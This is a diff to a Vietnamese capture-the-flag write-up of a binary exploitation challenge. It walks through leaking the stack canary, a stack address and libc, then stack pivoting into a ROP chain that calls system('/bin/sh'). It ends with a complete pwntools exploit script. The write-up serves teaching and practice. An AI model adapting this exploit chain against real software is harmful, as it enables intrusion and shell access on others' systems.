@@ -1200,7 +1200,7 @@ Sau khi đã nối chuỗi đến canary xong thì đã leak được canary:
 
 <img width="727" height="195" alt="image" src="https://github.com/user-attachments/assets/547f8981-f89e-4d85-9892-462c994328b9" />
 
-# 2. Leak Stack
+## 2. Leak Stack
 
 ### 2.1 Ret2main
 Cũng như bài A Gift for AT23 thì byte cuối của main luôn là a2. 
@@ -1251,7 +1251,7 @@ Nối chuỗi đến rồi leak được stack:
 
 <img width="732" height="182" alt="image" src="https://github.com/user-attachments/assets/f48914d7-996c-4f27-b6e7-624c0aa74597" />
 
-# 3. Leak Libc
+## 3. Leak Libc
 
 Trong vùng stack hiện tại không có địa chỉ libc để leak. Để tiếp tục khai thì cần đổi vùng stack sang chỗ khác.
 
@@ -1286,4 +1286,118 @@ Sau khi leave, ret:
 
 <img width="822" height="227" alt="image" src="https://github.com/user-attachments/assets/21c04bd5-23c2-44f6-8cf1-d061c3698cd0" />
 
-Lúc này rbp đã được đưa đến địa chỉ đích:
+Lúc này rbp đã được đưa đến địa chỉ đích.
+
+### 3.2 Leak libc
+
+Tính offset đến địa chỉ chứa libc:
+
+<img width="936" height="327" alt="image" src="https://github.com/user-attachments/assets/6cbde91d-de86-488f-abd5-d0121f2315e1" />
+
+Bây giờ nối chuỗi đến leak libc
+
+### Script:
+
+```py
+p.sendafter(b'>',b'a'*8)
+p.recvuntil(b'a'*8)
+ld_leak=u64(p.recv(6)+b'\x00\x00')
+libc.address=ld_leak-0x2a641	#tính về libc base
+log.info('ld_leak: '+hex(ld_leak))
+```
+
+Leak được libc:
+
+<img width="710" height="137" alt="image" src="https://github.com/user-attachments/assets/0f44386c-777b-4c08-bf40-9eb0a610153c" />
+
+## 4. Stack pivot thực thi ROPchain
+
+Vì không gian ghi đè hạn hẹp không thể tạo ROPchain ghi đè saved rip được. Vậy nên ta cần tạo sẵn ROPchain trong buffer rồi stack pivot đến đầu buffer để thực thi.
+
+<img width="900" height="236" alt="image" src="https://github.com/user-attachments/assets/d977e006-f761-4802-8784-f82a688ba530" />
+
+Khi ghi đè saved rbp bằng địa chỉ trước buffer thì sau 2 lần leave sẽ kéo rsp thẳng đến đầu buffer.
+
+Vì thế cần tạo payload chứa ROPchain, ghi đè saved rbp stack pivot và ghi đè saved rip đến câu lệnh leave, ret.
+
+### - Script:
+```py
+pop_rdi=libc.address+0x000000000003d61d
+
+payload=p64(pop_rdi) + p64(next(libc.search(b'/bin/sh')))
+payload+=p64(libc.sym['system'])
+payload+=p64(canary)
+payload+=p64(stack_leak)
+payload+=b'\xa0'
+p.sendafter(b'>',payload)
+```
+
+leave lần 1:
+
+<img width="906" height="241" alt="image" src="https://github.com/user-attachments/assets/2211df10-ac6a-4e73-acad-a0d207836a7b" />
+
+leave lần 2:
+
+<img width="902" height="206" alt="image" src="https://github.com/user-attachments/assets/f6baa1b0-7bff-4af4-b0dc-7a4ffb4e14a5" />
+
+Bây giờ thì lệnh ret sẽ thực thi ROPchain và gọi system.
+
+# RESULT
+
+<img width="1786" height="472" alt="image" src="https://github.com/user-attachments/assets/05bc2f92-83dc-4c50-b03d-c97dcfefe665" />
+
+# Full Script:
+
+```py
+#!/usr/bin/env python3
+from pwn import *
+exe = ELF("./a_gift_for_AT23_revenge_patched",checksec=False)
+libc = ELF("./libc.so.6",checksec=False)
+ld = ELF("./ld-2.44.so",checksec=False)
+
+context.binary = exe
+
+p=process(exe.path)
+
+#LEAK CANARY
+p.sendafter(b'>',b'A'*0x19)
+p.recvuntil(b'A'*0x19)
+canary=u64(b'\x00'+p.recv(7))
+log.info('canary: '+hex(canary))
+
+payload=b'\x00'*0x18
+payload+=p64(canary)
+payload+=b'\x00'*0x8
+payload+=b'\xa2'
+p.sendafter(b'>',payload)
+
+p.sendafter(b'>',b'A'*0x20)
+p.recvuntil(b'A'*0x20)
+stack_leak=u64(p.recv(6)+b'\x00\x00')
+log.info('stack_leak: '+hex(stack_leak))
+
+payload=b'\x00'*0x18
+payload+=p64(canary)
+payload+=p64(stack_leak+0x28)
+payload+=b'\x19'
+p.sendafter(b'>',payload)
+
+p.sendafter(b'>',b'a'*8)
+p.recvuntil(b'a'*8)
+ld_leak=u64(p.recv(6)+b'\x00\x00')
+libc.address=ld_leak-0x2a641
+log.info('ld_leak: '+hex(ld_leak))
+
+pop_rdi=libc.address+0x000000000003d61d
+
+payload=p64(pop_rdi) + p64(next(libc.search(b'/bin/sh')))
+payload+=p64(libc.sym['system'])
+payload+=p64(canary)
+payload+=p64(stack_leak)
+payload+=b'\xa0'
+p.sendafter(b'>',payload)
+
+p.interactive()
+```
+
+
